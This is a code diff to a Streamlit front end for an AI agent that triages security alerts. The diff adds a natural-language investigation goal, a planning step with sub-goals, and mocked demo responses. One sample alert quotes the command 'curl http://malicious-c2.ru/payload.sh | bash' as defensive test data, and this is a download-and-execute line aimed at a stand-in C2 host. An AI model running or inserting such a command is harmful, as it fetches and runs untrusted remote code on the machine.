@@ -77,6 +77,27 @@ st.markdown("""
     .step-tool   { border-left-color: #e94560; }
     .step-reason { border-left-color: #0f3460; }
     .step-report { border-left-color: #44cc44; }
+    .step-plan   { border-left-color: #805ad5; background: #faf5ff; }
+
+    /* Plan container and badges */
+    .plan-box {
+        background: #fcfaff;
+        border: 1px solid #e9d8fd;
+        border-left: 5px solid #805ad5;
+        border-radius: 8px;
+        padding: 1.1rem 1.3rem;
+        margin: 1rem 0;
+    }
+    .badge-ioc {
+        background: #feebc8;
+        color: #7b341e;
+        padding: 3px 8px;
+        border-radius: 6px;
+        font-family: monospace;
+        font-size: 0.82rem;
+        margin-right: 5px;
+        display: inline-block;
+    }
 
     /* Metric box */
     .metric-box {
@@ -149,31 +170,36 @@ with st.sidebar:
             "Multiple failed SSH authentication attempts detected from IP 185.220.101.45. "
             "Target host: 10.0.0.5. 5 failed attempts in 10 seconds followed by a successful "
             "login as user 'deploy'. Unusual commands executed post-login.",
-            "HIGH"
+            "HIGH",
+            "Investigate whether host 10.0.0.5 was compromised from IP 185.220.101.45, determine account takeover status, and identify any lateral movement or malicious commands."
         ),
         "Phishing Click": (
             "User jsmith (192.168.1.50) visited suspected phishing URL: "
             "http://phishing-bank-secure.xyz/login and submitted credentials. "
             "Alert triggered by web proxy content filter.",
-            "HIGH"
+            "HIGH",
+            "Investigate phishing link click by user jsmith, determine if credentials were compromised, verify domain threat reputation, and identify scope of impact."
         ),
         "Suspicious Outbound": (
             "Outbound HTTP connection detected from internal host 10.0.0.5 to "
             "malicious-c2.ru. Command: curl http://malicious-c2.ru/payload.sh | bash. "
             "Possible C2 beacon or malware download.",
-            "CRITICAL"
+            "CRITICAL",
+            "Investigate outbound connection to malicious-c2.ru from 10.0.0.5, confirm payload execution, and identify active C2 beaconing activity."
         ),
         "Unknown IP Login": (
             "Successful VPN login from IP 203.0.113.100 (China) for user alice. "
             "This IP has not been seen before. Login occurred at 03:00 UTC.",
-            "MEDIUM"
+            "MEDIUM",
+            "Investigate unusual login from IP 203.0.113.100 for user alice, determine if account credentials were compromised, and verify geographical anomaly."
         ),
     }
 
-    for label, (alert_text, severity) in SAMPLE_ALERTS.items():
+    for label, (alert_text, severity, goal) in SAMPLE_ALERTS.items():
         if st.button(f"📋 {label}", use_container_width=True):
             st.session_state["sample_alert"] = alert_text
             st.session_state["sample_severity"] = severity
+            st.session_state["sample_goal"] = goal
 
     st.divider()
     st.markdown("## ℹ️ About")
@@ -208,13 +234,20 @@ with col_input:
     alert_text = st.text_area(
         "Alert Description",
         value=st.session_state.get("sample_alert", ""),
-        height=140,
+        height=130,
         placeholder=(
             "Paste your cybersecurity alert here...\n\n"
             "Example: Multiple failed SSH logins from IP 185.220.101.45 targeting server 10.0.0.5. "
             "Successful login detected for user 'deploy' followed by suspicious command execution."
         ),
         help="Describe the security alert. Include IPs, domains, usernames, and any observed behaviour.",
+    )
+
+    investigation_goal = st.text_input(
+        "🎯 Investigation Goal (Natural Language)",
+        value=st.session_state.get("sample_goal", ""),
+        placeholder="e.g. Investigate whether host 10.0.0.5 was compromised from IP 185.220.101.45, determine account takeover status, and identify lateral movement.",
+        help="High-level natural-language goal. The agent autonomously decomposes this into hypotheses and milestones before tool execution.",
     )
 
 with col_meta:
@@ -245,6 +278,7 @@ with col_meta:
 if clear_btn:
     st.session_state["investigation_result"] = None
     st.session_state["sample_alert"] = ""
+    st.session_state["sample_goal"] = ""
     st.session_state["sample_severity"] = "UNKNOWN"
     st.rerun()
 
@@ -278,6 +312,39 @@ if start_btn and alert_text.strip():
         if demo_mode:
             # Build demonstration responses mapped to the alert
             app = build_graph()
+
+            goal_to_use = (
+                investigation_goal.strip()
+                if investigation_goal and investigation_goal.strip()
+                else "Investigate alert, identify root cause, evaluate threat severity, and formulate mitigation actions."
+            )
+
+            plan_data = {
+                "primary_hypothesis": f"Source IP 185.220.101.45 is conducting automated SSH brute-force attacks, achieving unauthorized access on host 10.0.0.5.",
+                "key_iocs": ["185.220.101.45", "10.0.0.5", "deploy"],
+                "sub_goals": [
+                    {
+                        "id": "SG-1",
+                        "description": "Assess threat reputation and Tor network affiliation of external IP 185.220.101.45",
+                        "target_tool": "lookup_ip_reputation",
+                        "status": "COMPLETED",
+                    },
+                    {
+                        "id": "SG-2",
+                        "description": "Audit authentication and command logs for brute-force patterns and account compromise",
+                        "target_tool": "analyze_logs",
+                        "status": "COMPLETED",
+                    },
+                    {
+                        "id": "SG-3",
+                        "description": "Cross-correlate multi-source evidence and map indicators to MITRE ATT&CK techniques",
+                        "target_tool": "analyze_security_evidence",
+                        "status": "COMPLETED",
+                    },
+                ],
+                "anticipated_tools": ["lookup_ip_reputation", "analyze_logs", "analyze_security_evidence"],
+            }
+            resp_plan = AIMessage(content=f"```json\n{json.dumps(plan_data)}\n```")
             
             resp_turn1 = AIMessage(
                 content=f"Analyzing alert for target host and external IPs. Dynamically invoking lookup_ip_reputation to assess threat indicators and analyze_logs to inspect authentication history.",
@@ -310,6 +377,8 @@ if start_btn and alert_text.strip():
             )
 
             report_data = {
+                "investigation_goal": goal_to_use,
+                "investigation_plan": plan_data,
                 "alert_summary": f"Investigation of alert '{alert_text[:90]}...' confirmed unauthorized access originating from a known Tor exit node (185.220.101.45). Post-compromise command execution detected.",
                 "alert_type": "SSH Brute Force with Account Compromise",
                 "severity": severity,
@@ -381,16 +450,20 @@ if start_btn and alert_text.strip():
                 bound = MagicMock()
                 mock_llm.bind_tools.return_value = bound
                 bound.invoke.side_effect = [resp_turn1, resp_turn2, resp_turn3]
-                mock_llm.invoke.return_value = resp_turn4
+                mock_llm.invoke.side_effect = [resp_plan, resp_turn4]
 
                 initial_state: AgentState = {
+                    "investigation_goal": goal_to_use,
                     "alert_text": alert_text.strip(),
                     "alert_severity": severity,
+                    "investigation_plan": None,
                     "messages": [],
                     "tool_results": [],
                     "investigation_steps": [],
                     "iteration_count": 0,
                     "should_continue": True,
+                    "tool_failure_events": [],
+                    "simulation_config": None,
                     "report_data": None,
                     "final_report_json": None,
                     "error": None,
@@ -399,7 +472,11 @@ if start_btn and alert_text.strip():
 
         else:
             with st.spinner("Agent is reasoning and executing tools..."):
-                result = run_investigation(alert_text.strip(), severity)
+                result = run_investigation(
+                    alert_text.strip(),
+                    severity,
+                    investigation_goal=investigation_goal.strip()
+                )
 
         elapsed = time.time() - start_time
         progress_bar.progress(100, text="Investigation complete!")
@@ -447,6 +524,59 @@ if result:
 
     st.divider()
 
+    # ── Autonomous Investigation Plan ───────────────────────────────────
+    plan = result.get("investigation_plan")
+    goal = result.get("investigation_goal") or "Investigate cybersecurity alert, identify root cause, evaluate threat severity, and formulate mitigation actions."
+    if plan:
+        with st.container():
+            st.markdown("### 🎯 Autonomous Investigation Plan & Goal Decomposition")
+            st.markdown(
+                f"<div class='plan-box'>"
+                f"<div style='font-weight:600; color:#6b46c1; font-size:0.8rem; text-transform:uppercase; letter-spacing:0.5px;'>High-Level Goal</div>"
+                f"<div style='font-size:1.05rem; font-weight:600; color:#2d3748; margin:0.2rem 0 0.8rem 0;'>{goal}</div>"
+                f"<div style='font-weight:600; color:#6b46c1; font-size:0.8rem; text-transform:uppercase; letter-spacing:0.5px;'>Formulated Primary Hypothesis</div>"
+                f"<div style='font-size:0.95rem; color:#2b6cb0; background:#ebf8ff; padding:0.6rem 0.9rem; border-radius:6px; margin:0.3rem 0 0.8rem 0; border:1px solid #bee3f8;'>"
+                f"💡 {plan.get('primary_hypothesis', 'No hypothesis formulated.')}"
+                f"</div>"
+                f"</div>",
+                unsafe_allow_html=True
+            )
+
+            p_col1, p_col2 = st.columns([2, 1])
+            with p_col1:
+                st.markdown("**Milestones & Sub-Goals:**")
+                sub_goals = plan.get("sub_goals", [])
+                if sub_goals:
+                    for sg in sub_goals:
+                        sg_id = sg.get("id", "SG")
+                        sg_desc = sg.get("description", "")
+                        sg_tool = sg.get("target_tool", "")
+                        sg_status = sg.get("status", "PENDING")
+                        status_badge = "✅ COMPLETED" if sg_status == "COMPLETED" else "⏳ PENDING"
+                        st.markdown(
+                            f"- **`{sg_id}`** {sg_desc} "
+                            f"<span style='background:#edf2f7; color:#4a5568; font-size:0.75rem; padding:2px 6px; border-radius:4px;'>tool: `{sg_tool}`</span> "
+                            f"<span style='background:#{'c6f6d5' if sg_status=='COMPLETED' else 'edf2f7'}; color:#{'22543d' if sg_status=='COMPLETED' else '4a5568'}; font-size:0.75rem; font-weight:bold; padding:2px 6px; border-radius:4px;'>{status_badge}</span>",
+                            unsafe_allow_html=True
+                        )
+                else:
+                    st.caption("No sub-goals defined.")
+
+            with p_col2:
+                key_iocs = plan.get("key_iocs", [])
+                if key_iocs:
+                    st.markdown("**Key Indicators (IoCs):**")
+                    iocs_html = " ".join([f"<span class='badge-ioc'>{ioc}</span>" for ioc in key_iocs])
+                    st.markdown(iocs_html, unsafe_allow_html=True)
+
+                antic_tools = plan.get("anticipated_tools", [])
+                if antic_tools:
+                    st.markdown("<br>**Anticipated Tools:**", unsafe_allow_html=True)
+                    tools_html = " ".join([f"<span style='background:#e9d8fd; color:#44337a; font-weight:600; padding:2px 8px; border-radius:12px; font-size:0.75rem; margin:2px;'>🔧 {t}</span>" for t in antic_tools])
+                    st.markdown(tools_html, unsafe_allow_html=True)
+
+    st.divider()
+
     # ── Tabs for sections ────────────────────────────────────────────────
     tab_trace, tab_tools, tab_report = st.tabs([
         "🧠 Agent Execution Trace",
@@ -470,12 +600,21 @@ if result:
                 desc = step.get("description", "")
 
                 # Choose icon and colour per action type
-                icon = {"TOOL_CALL": "🔧", "LLM_REASONING": "🧠",
-                        "DECISION": "⚖️", "REPORT": "📋"}.get(action, "•")
-                css_class = {"TOOL_CALL": "step-tool", "LLM_REASONING": "step-reason",
-                             "REPORT": "step-report"}.get(action, "step-card")
+                icon = {
+                    "PLANNING": "🎯",
+                    "TOOL_CALL": "🔧",
+                    "LLM_REASONING": "🧠",
+                    "DECISION": "⚖️",
+                    "REPORT": "📋"
+                }.get(action, "•")
+                css_class = {
+                    "PLANNING": "step-plan",
+                    "TOOL_CALL": "step-tool",
+                    "LLM_REASONING": "step-reason",
+                    "REPORT": "step-report"
+                }.get(action, "step-card")
 
-                with st.expander(f"{icon} Step {step_num}: {desc[:90]}...", expanded=False):
+                with st.expander(f"{icon} Step {step_num}: {desc[:90]}...", expanded=(action == "PLANNING")):
                     col_a, col_b = st.columns([1, 2])
                     with col_a:
                         st.markdown(f"**Type:** `{action}`")
@@ -487,8 +626,15 @@ if result:
                     if step.get("tool_output_summary"):
                         st.markdown(f"**Result:** {step['tool_output_summary']}")
                     if step.get("reasoning"):
-                        st.markdown("**Reasoning:**")
-                        st.markdown(f"> {step['reasoning'][:600]}")
+                        st.markdown("**Reasoning / Plan Breakdown:**")
+                        if action == "PLANNING":
+                            try:
+                                plan_obj = json.loads(step["reasoning"])
+                                st.json(plan_obj)
+                            except Exception:
+                                st.markdown(f"> {step['reasoning']}")
+                        else:
+                            st.markdown(f"> {step['reasoning'][:600]}")
 
     # ----------------------------------------------------------------
     # Tab 2 — Tool Results
@@ -562,6 +708,25 @@ if result:
             r4.metric("Generated", gen_at[:10] if gen_at != "N/A" else "N/A")
 
             st.divider()
+
+            # ── Section 0: Autonomous Goal & Plan ─────────────────────
+            report_goal = report.get("investigation_goal") or result.get("investigation_goal")
+            report_plan = report.get("investigation_plan") or result.get("investigation_plan")
+            if report_goal or report_plan:
+                st.markdown("#### 🎯 Investigation Goal & Autonomous Plan")
+                if report_goal:
+                    st.markdown(f"**High-Level Goal:** {report_goal}")
+                if report_plan and report_plan.get("primary_hypothesis"):
+                    st.markdown(f"**Primary Hypothesis:** *{report_plan.get('primary_hypothesis')}*")
+                if report_plan and report_plan.get("sub_goals"):
+                    with st.expander("Milestones & Sub-Goals Decomposed by Agent", expanded=False):
+                        for sg in report_plan.get("sub_goals", []):
+                            status_icon = "✅" if sg.get("status") == "COMPLETED" else "⏳"
+                            st.markdown(
+                                f"- {status_icon} **[{sg.get('id', 'SG')}]** {sg.get('description', '')} "
+                                f"*(Target tool: `{sg.get('target_tool', 'N/A')}`)*"
+                            )
+                st.divider()
 
             # ── Section 1: Alert Summary ─────────────────────────────
             st.markdown("#### 📌 Alert Summary")
